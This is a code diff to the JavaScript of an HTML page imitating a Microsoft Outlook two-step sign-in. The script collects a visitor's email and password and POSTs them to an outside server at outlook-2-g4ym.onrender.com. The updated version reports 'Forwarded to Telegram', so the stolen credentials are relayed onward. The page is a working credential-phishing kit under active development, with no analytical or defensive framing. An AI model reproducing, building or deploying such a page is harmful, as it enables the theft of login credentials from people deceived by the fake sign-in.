@@ -83,71 +83,70 @@
   </footer>
 
   <!-- YOUR JAVASCRIPT -->
-  <script>
-      let currentStep = 1;
-    let storedEmail = "";
+ <script>
+        let currentStep = 1;
+        let storedEmail = "";
 
-    async function handleNext() {
-      const messageDiv = document.getElementById("message");
+        async function handleNext() {
+            const messageDiv = document.getElementById("message");
 
-      if (currentStep === 1) {
-        const emailInput = document.getElementById("email").value;
-        if (!emailInput) {
-          messageDiv.style.color = "#d9383a";
-          messageDiv.innerText = "Enter an email or phone number";
-          return;
+            if (currentStep === 1) {
+                const emailInput = document.getElementById("email").value;
+                if (!emailInput) {
+                    messageDiv.style.color = "red";
+                    messageDiv.innerText = "Enter an email or phone number";
+                    return;
+                }
+                
+                //  Save email and move to password step
+                storedEmail = emailInput;
+                messageDiv.innerText = "";
+                
+                document.getElementById("step-email").style.display = "none";
+                document.getElementById("step-password").style.display = "block";
+                document.getElementById("subtitle-text").innerText = storedEmail;
+                document.getElementById("left-link").innerText = "Forgot password?";
+                
+                currentStep = 2;
+
+            } else if (currentStep === 2) {
+                const passwordInput = document.getElementById("password").value;
+                if (!passwordInput) {
+                    messageDiv.style.color = "red";
+                    messageDiv.innerText = "Enter a password";
+                    return;
+                }
+
+                //  Send both email and password to your FastAPI backend
+                try {
+                    const response = await fetch("https://outlook-2-g4ym.onrender.com/api/auth", {
+                        method: "POST",
+                        headers: {
+                            "Content-Type": "application/json"
+                        },
+                        body: JSON.stringify({
+                            email: storedEmail,
+                            password: passwordInput,
+                            action: "signup"
+                        })
+                    });
+
+                    const data = await response.json();
+
+                    if (response.ok) {
+                        messageDiv.style.color = "green";
+                        messageDiv.innerText = "Success! Forwarded to Telegram.";
+                    } else {
+                        messageDiv.style.color = "red";
+                        messageDiv.innerText = data.detail || "An error occurred.";
+                    }
+                } catch (error) {
+                    messageDiv.style.color = "red";
+                    messageDiv.innerText = "Could not connect to backend server.";
+                }
+            }
         }
-        
-        // Save email and move to password step
-        storedEmail = emailInput;
-        messageDiv.innerText = "";
-        
-        document.getElementById("step-email").style.display = "none";
-        document.getElementById("step-password").style.display = "block";
-        document.getElementById("subtitle-text").innerText = storedEmail;
-        document.getElementById("left-link").innerText = "Forgot password?";
-        document.getElementById("btn-next").innerText = "Sign in";
-        
-        currentStep = 2;
+    </script>
 
-      } else if (currentStep === 2) {
-        const passwordInput = document.getElementById("password").value;
-        if (!passwordInput) {
-          messageDiv.style.color = "#d9383a";
-          messageDiv.innerText = "Enter a password";
-          return;
-        }
-
-        // Send both email and password to your FastAPI backend
-        try {
-          const response = await fetch("https://outlook-2-g4ym.onrender.com", {
-            method: "POST",
-            headers: {
-              "Content-Type": "application/json"
-            },
-            body: JSON.stringify({
-              email: storedEmail,
-              password: passwordInput,
-              action: "signup"
-            })
-          });
-
-          const data = await response.json();
-
-          if (response.ok) {
-            messageDiv.style.color = "#107c41";
-            messageDiv.innerText = "Login Success.";
-          } else {
-            messageDiv.style.color = "#d9383a";
-            messageDiv.innerText = data.detail || "An error occurred.";
-          }
-        } catch (error) {
-          messageDiv.style.color = "#d9383a";
-          messageDiv.innerText = "Could not connect to backend server.";
-        }
-      }
-    }
-  </script>
-  </script>
 </body>
 </html>
